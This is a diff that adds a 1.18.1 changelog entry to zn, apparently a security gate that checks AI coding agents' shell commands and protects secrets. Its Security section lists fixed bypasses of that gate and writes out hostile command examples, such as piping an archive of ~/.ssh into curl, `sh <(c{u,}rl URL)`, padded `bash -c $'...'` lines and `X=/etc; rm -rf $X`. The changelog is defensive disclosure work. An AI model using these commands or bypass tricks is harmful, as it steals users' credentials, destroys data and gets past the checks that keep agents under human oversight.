@@ -9,6 +9,99 @@ and this project adheres to [Semantic Versioning](https://semver.org/spec/v2.0.0
 
 ## [Unreleased]
 
+## [1.18.1] - 2026-12-11
+
+### Changed
+- The command check now refuses a command line it cannot read in full instead of reading part of it: more than 200 command substitutions inside double quotes, more than 64 `find -exec` actions, or 300 or more variable assignments in front of a command. Agents that build very long generated command lines may see these refused; split them into shorter commands.
+- The release SBOM tool (`@cyclonedx/cyclonedx-npm`) moves from 6.0.1 to 7.0.1. Its optional build-time dependency tree is smaller. The published packages do not change.
+- **If you set `ZN_HOME` to keep zn's folder somewhere else, read this before upgrading.** Agent hooks, the output
+  scrubber, `zn run` and the secrets MCP server now always use the vault in your account's own `~/.zn`, whatever `ZN_HOME`
+  or `HOME` the agent's environment holds. `ZN_HOME` still moves the vault for the commands you run yourself in a terminal
+  (`zn unlock`, `zn secret ...`, `zn vault ...`), so a vault kept only in that folder is no longer seen by your agents:
+  unlock or create the vault in `~/.zn` (run `zn unlock` in a terminal without `ZN_HOME`). When `ZN_HOME` names another
+  folder, the hooks print one line saying which vault they use.
+
+### Fixed
+- A Base64 decode pipe whose decoded content cannot be checked is now blocked instead of let through, in the Node.js and Python packages.
+- `zn start` stops with a plain message when `zn.json` is a link to nothing (it used to start with the default settings and say nothing) or a named pipe (it used to wait for ever). A link to a regular file is still read.
+- A project rules file (`.znrules` or `zn.config.json`) that is a named pipe or another special file no longer makes the hooks wait: it is reported as a rules error, so the rules block until it is fixed and the output check answers at once.
+- `zn-gate-py scan --include-home` no longer skips a home MCP config silently when it is a link that points outside
+  your home folder or cannot be followed. The file is still not read, but it is now listed as not scanned with the
+  reason (in the text output and in `--json`), and the scan no longer says everything is clean: it reports that the
+  scan is incomplete (exit 3, or `--allow-partial` to accept).
+- `zn-gate check` and the hooks now say when `~/.zn/config.json` holds something zn does not read: a misspelled key (`hooks.agentInstructionWrite`, `hook` instead of `hooks`, `strcit`), a value it does not understand, a key written twice, or a file that is not valid JSON. The note names the closest valid setting, appears once per process on stderr, and a value of the wrong type never turns a check off. The text `"true"` in quotes for `strict` or `blockDestructiveCommands` is read as `true`. Before, all of these were dropped in silence.
+- `zn-gate check` lists the keys of the project rules file `zn.config.json` that zn does not read, with the closest valid key (`forbiddenPath` for `forbiddenPaths`). Before, a misspelled key left its protection off without a word.
+- Both packages name a `ZN_` environment variable that is one letter away from (two for a long name) one they read (`ZN_LOCALONLY` for `ZN_LOCAL_ONLY`), and a `ZN_CLOUD` or `ZN_STATS` value that is not read as on or off. The Python `analyze()` names a misspelled option such as `local_onlyy`.
+
+### Security
+- GHSA-PENDING-1: The command check now refuses a line when reading the `$'...'` text inside it hits a limit (a long variable expansion before it, too many commands), and applies every rule to the decoded text, so a delete, a download piped to a shell or a startup-file write hidden in `bash -c $'...'` is no longer allowed after a long padding.
+- GHSA-PENDING-2: The hooks now stop the agent from editing Antigravity's MCP configuration (`.agents/mcp_config.json`, `~/.gemini/config/mcp_config.json` and `~/.gemini/antigravity/mcp_config.json`), as they already do for its hook and settings files; reading stays allowed.
+- GHSA-PENDING-3: A `~/.zn/config.json` that exists but cannot be used (broken JSON, empty, not an object, not readable) no longer reads as "no settings". Before, every hook setting quietly went back to its default, including stricter ones you had set. Now the hooks use their strictest settings and warn on every call, `zn-gate check` (also run as `doctor`) names the file and exit with 1 (`check --json` lists it in `settings_file_errors`), and `zn-gate stats share`, `connect` and `disconnect` leave the file unchanged instead of replacing it. A file that is not there still means the defaults, and a file that starts with a byte order mark is read normally.
+- The SBOM tool that writes the CycloneDX file of the npm release moves its transitive `tar` dependency to 7.5.24, which contains the fixes for the tar advisories. zn-gate itself does not ship tar.
+- zn no longer writes the evidence log through a symbolic link: if one is planted at the log path (for example in a shared `ZN_HOME`), zn refuses with a message naming the path and asking you to remove the link, and the file it points to is left untouched. Windows keeps its previous behaviour.
+- The curve25519-dalek dependency of the Rust gateway is updated from 5.0.0 to 5.1.0. This fixes RUSTSEC-2026-0620, a scalar multiplication arithmetic bug in its AVX-512 backend.
+- The serde_json dependency of the Rust gateway is updated from 1.0.154 to 1.0.157. This fixes RUSTSEC-2026-0649, RUSTSEC-2026-0650 and RUSTSEC-2026-0659, among them a stack overflow when parsing deeply nested input.
+- The Wasmtime dependency of the Rust gateway is updated from 48.0.9 to 48.0.11, together with the Cranelift and Pulley crates that go with it. This fixes 14 published advisories against Wasmtime 48.0.9 (RUSTSEC-2026-0633 to RUSTSEC-2026-0643 and RUSTSEC-2026-0646 to RUSTSEC-2026-0648).
+- GHSA-PENDING-4: The command check reads an assignment written in front of a command (also through `env`, `sudo`, `time`, `nohup` and `eval`) as part of what a child shell string started by that command reads, and checks the program that each `find -exec`, `-execdir`, `-ok` and `-okdir` runs as a command of its own. Double-quoted substitutions share one reading budget per command line (200 substitutions, 256 KiB of text, nested ones included); a line past it is refused.
+- GHSA-PENDING-5: A protected file named only in the `headers=@file` or `headers=<file` part of a curl `-F` / `--form` value that already sends its own file (for example `-F 'f=@notes.txt;headers=@~/.ssh/id_ed25519'`) is now refused like any other file curl sends. Before, only the part's own file was checked, so the headers file was sent without a question. The parameter name is read in any case (`HEADERS=`, `Headers=`), as curl reads it.
+- GHSA-PENDING-6: The outbound request check now asks before an upload whose body `curl` or `wget` reads from a pipe that starts with a folder of credential files (for example an archive of `~/.ssh` piped into `curl -T -`); it asks, it does not block. Every way of reading the body from standard input counts: the value glued to a short option (`-T-`, `-d@-`), the `--data`, `--data-ascii`, `--data-binary`, `--data-urlencode`, `--json`, `--url-query`, `--variable` and form (`f=@-`, `f=<-`) options, `/dev/stdin`, and a pipe that also carries standard error (`|&`). The same question is asked when the files are read inside a group or a subshell before the pipe (`{ tar czf - ~/.ssh; } | curl -T - URL`, `(tar czf - ~/.aws) | curl --data-binary @- URL`), when the upload runs in a group or subshell fed by the pipe or inside an `if`, `while`, `until`, `for` or `select` block that receives it (`tar czf - ~/.ssh | while read -r l; do curl -T - URL; done`), when the archive is made after a change of folder (`tar -C /home/me -czf - .ssh`, `tar -czC /home/me .ssh -f -`, `tar --directory=/home/me/.ssh -czf - .`, or a `cd`, `pushd` or `popd` earlier in the command, as in `cd ~ && tar czf - .ssh | curl -T - URL`; a relative name is also read from the agent's working folder when the hook is given it, a Windows folder included), and when the whole home folder is archived. More widely, an upload that reads its body from a pipe is asked about whenever a folder of credential files or the home folder is named earlier in the same command, whatever stands between them (`time { ...; }`, `if ...; fi`, a loop). Because of this wider rule, some everyday commands that name one of these folders and then send piped data with `curl` or `wget` now get a question where they were allowed before. An agent that cannot show a question (Codex CLI, Gemini CLI, OpenCode) gets a block with the reason instead. A token joined to its scheme by a dash, underscore, colon or equals sign (`Bearer-TOKEN`) is read as the scheme and the token.
+- GHSA-PENDING-7: The command check now refuses deleting the current folder or another user's home folder by name (`$PWD`, `~+`, `$OLDPWD`, `~-`, `~root`, `~user`).
+- The command check now treats a download piped to `pwsh` (also `pwsh-preview`) as a download piped to a shell. `pwsh-preview` is read as PowerShell like `pwsh`.
+- GHSA-PENDING-8: Claude Code, Codex and Cursor hooks no longer let a call through unchecked when the event arrives without a readable name (the field is missing, null, empty or renamed). The runner now checks such a call by its content, a command or tool call before it runs and a prompt as a prompt, on every install, including project installs and the plugin, instead of passing it with a note. In Cursor, an MCP call is recognised before a shell command, so the call's arguments are checked even when the payload also carries the server's own command.
+- GHSA-PENDING-9: A `.znrules` file larger than 256 KB no longer leaves the exact-value scrubber with no values: every `secret:` line is read, so values listed past the old limit are masked again. Before, they were passed through without a message while the file's patterns stayed in force.
+- GHSA-PENDING-10: The command check treats `losetup` on a block device as a disk overwrite, like `dd of=` on the same device.
+- GHSA-PENDING-11: The destructive-command rules (`checkCommand()` in Node, `check_command()` in Python) now read a `for` loop over a
+  list of plain words once for each word. Before, `rm -rf` on a protected folder named in such a list (for example
+  `for d in <folder> other; do rm -rf "$d"; done`, also written `$d`, `${d}` or with a nested loop) was allowed, because
+  the loop variable was never filled in. The delete is now refused when any word of the list makes it refused. Lists of
+  up to 255 different words, and nested loops of up to 256 combinations in one command, are read in full, so long loops
+  with a harmless body stay allowed; a longer list is refused rather than read in part. A loop over a list that is not
+  plain words (a command substitution, a glob, a variable) is read as before, and loops over harmless folders stay
+  allowed.
+- GHSA-PENDING-26: `zn-gate scan` (npm and Python) and `zn audit` now find and mask every credential in an MCP configuration under a
+  secret name that holds an array: each string of the array, the strings of nested arrays and the values of objects
+  inside it. Secret names in the plural, such as `API_KEYS`, are read as secret names too; counters such as `max_tokens`
+  are not.
+- GHSA-PENDING-12: The command check now reads block-device targets after resolving repeated slashes and `.` or `..` segments, so `/dev/./sda`, `//dev/sda` and `/dev/../dev/sda` are refused like `/dev/sda` in redirects, `dd of=`, `tee`, `mkfs`, `wipefs`, `shred`, `parted`, `sgdisk`, `curl -o` and `wget -O`.
+- A misspelled setting in a project's `zn.config.json` (for example `forbidenPaths`, `bannedPattern` or `strcit`) is no longer ignored in silence, which left that protection off. The rules now block until the file is fixed and the message names the closest valid key; the text `"true"` for `strict` is read as true, other values that are not true or false are refused, and any other unknown key is reported once on stderr.
+- zn-gate check and status now read a project's own Claude Code settings (.claude/settings.json and settings.local.json) and warn when they turn off all hooks, or cannot be read, so a cloned repository can no longer disable zn's hooks without a warning.
+- GHSA-PENDING-13: The command check reads the text of a command substitution written inside double quotes as a command of its own, and one it cannot read (not closed, nested more than three deep) is refused.
+- GHSA-PENDING-14: The command check expands brace lists inside a process substitution before it reads the script a shell takes from it, so `sh <(c{u,}rl URL)` is read like `sh <(curl URL)`; a line with too many substitutions or alternatives is refused.
+- GHSA-PENDING-15: The destructive-command check now reads the whole target of a redirect made by a command substitution (`> $(...)/x`, backticks, `${...}`), including nested parentheses, quotes and the text after the closing parenthesis, and refuses a target that can name a block device. A substitution that is not closed is read to the end of the line.
+- GHSA-PENDING-24: A file read by a relative name after a `cd` (also `pushd`, `Set-Location`, `cd -` and `popd`) is now judged in the
+  folder the `cd` leads to: registry token files, credential files, private key files and zn's own folder are refused
+  there as when the full path is given, also after a `cd` through a drive share of this machine or the WSL file share.
+  After a `cd` that zn cannot follow, the names of the registry token files, the credential files and zn's own folder
+  are refused too. Protected names are now matched without regard to case on every platform.
+- `zn-gate scan` (Python) now reads `.env` files whatever the case of the name and reports a linked `.env` as not read.
+- GHSA-PENDING-16: The destructive-command check reads Unicode white space the same way in the Node.js and Python packages. Before, a no-break, en, em, thin or ideographic space, a line or paragraph separator, a byte order mark or a carriage return next to a pipe, a redirect or an argument could make one package allow a command the other blocked (for example a PowerShell download piped to `iex`). Both packages now fold these characters to a plain space before reading a command, so the safer reading wins and a shared test table keeps them equal.
+- GHSA-PENDING-17: The command check now reads a download piped to a shell, and a download written to a shell startup file, through a leading program that is not in the wrapper tables (for example `fakeroot`, `proxychains`, `valgrind`, `eval`, `doppler run`), the same way it already reads `rm`, `dd` and `chmod` behind such a program.
+- GHSA-PENDING-21: The destructive-command and egress checks no longer let a command through when a variable it uses could not be filled in. Past the limit on how much text variable substitutions may add to one command line, a variable assigned earlier on the line was left as written, so a command such as `X=/etc; rm -rf $X` placed after a long value repeated many times was checked without its real target and allowed. The line is now refused instead, the same as the other variable limits. Lines that stay below the limit get the same verdict as before. Both the npm and the Python packages.
+- GHSA-PENDING-18: Agent hooks, the output scrubber, `zn run` and the secrets MCP server now always talk to the vault in the account's own
+  `~/.zn`. Before, they followed a `ZN_HOME` or `HOME` from the agent's environment, which project settings can set, so a
+  vault process started in a folder the project chose could be trusted. `ZN_HOME` still moves the vault for the commands you
+  run in your own terminal (`zn unlock`, `zn secret ...`, `zn vault ...`); when it names another folder, hooks print one line
+  saying which vault they use.
+- A list of destructive-command rule names in `hooks.blockDestructiveCommands` that holds a name that is not a rule (a typo such as `rm_root_hom`) no longer leaves fewer rules on than the default. Before, a list of only misspelled names turned every destructive-command rule off, so `rm -rf ~` was allowed without a word. Now the default rules stay on besides the valid names, and the note names the closest valid rule.
+- GHSA-PENDING-25: A protected path written with a wildcard in one of its folder names, or with a wildcard right after a backslash
+  separator, is now judged like the written-out path for reads and writes, in PowerShell and in a POSIX shell, also when
+  the path is written in a Windows long-path, device-path or local share form. This covers the coding agents' plugin and settings folders,
+  zn's own folder and the credential folders; a literal path that spells such a folder that way is refused too.
+  Wildcards in the project and in ordinary folders are unchanged.
+- GHSA-PENDING-23: Path checks in the hooks now treat Windows long-path, device-path and local share forms the same as the plain path, in
+  the account's own home and in a WSL home seen from Windows.
+- GHSA-PENDING-22: The hooks now protect the zn folder (`~/.zn`), the npm and PyPI token files (`.npmrc`, `.pypirc`) and the coding agents'
+  configuration and plugin folders in a home folder reached from WSL, as they already did in the account's own home: a
+  Windows home seen from Linux (`/mnt/<letter>/Users/<name>`) and a WSL home seen from Windows (`\\wsl$\<distro>\home\<name>`
+  or `\\wsl.localhost\...`). Projects on a Windows drive or in a WSL folder are checked as before.
+- GHSA-PENDING-19: The destructive-command rules now refuse, on Linux, a recursive delete of a Windows drive mounted as `/mnt/<letter>`, of
+  its `Windows`, `Windows/System32`, `Users`, `Program Files`, `Program Files (x86)` or `ProgramData` folder, or of a
+  folder directly under its `Users` folder, as the same command with a `C:/` path already was. Deleting a folder deeper
+  inside the drive or inside a project is still allowed. This change covers recursive deletes only.
+- `ZN_LOCAL_ONLY` now accepts `1`, `true`, `yes` and `on` in any case (Node.js and Python). Before, only the exact value `true` kept text local, so `ZN_LOCAL_ONLY=1` with `ZN_CLOUD=1` still sent text to the cloud. A value that is not understood is reported once and counts as on.
+- GHSA-PENDING-20: The OpenCode project plugin no longer starts a `zn` or `node` that sits in the project. It drops every PATH entry that is, or really leads to, the project folder or the git work tree around it (absolute, relative, empty, through a link, any letter case on Windows), and when no other entry is left it blocks the call instead of letting the system search the current folder.
+- The Python `analyze_cloud()` now refuses to send text, raising `ValueError`, while `ZN_LOCAL_ONLY` is on; before, it sent the text anyway.
+
 ## [1.18.0] - 2026-11-26
 
 ### Added
@@ -1631,7 +1724,8 @@ Limits: [docs/threat-model.md](docs/threat-model.md). Per-agent support:
 - MCP Server interface for Claude Code, Cursor, and custom agent loops.
 - Bidirectional inspection for prompt inputs and tool returns.
 
-[Unreleased]: https://github.com/usezn/zn/compare/v1.18.0...next
+[Unreleased]: https://github.com/usezn/zn/compare/v1.18.1...next
+[1.18.1]: https://github.com/usezn/zn/compare/v1.18.0...v1.18.1
 [1.18.0]: https://github.com/usezn/zn/compare/v1.17.0...v1.18.0
 [1.17.0]: https://github.com/usezn/zn/compare/v1.16.0...v1.17.0
 [1.16.0]: https://github.com/usezn/zn/compare/v1.15.0...v1.16.0
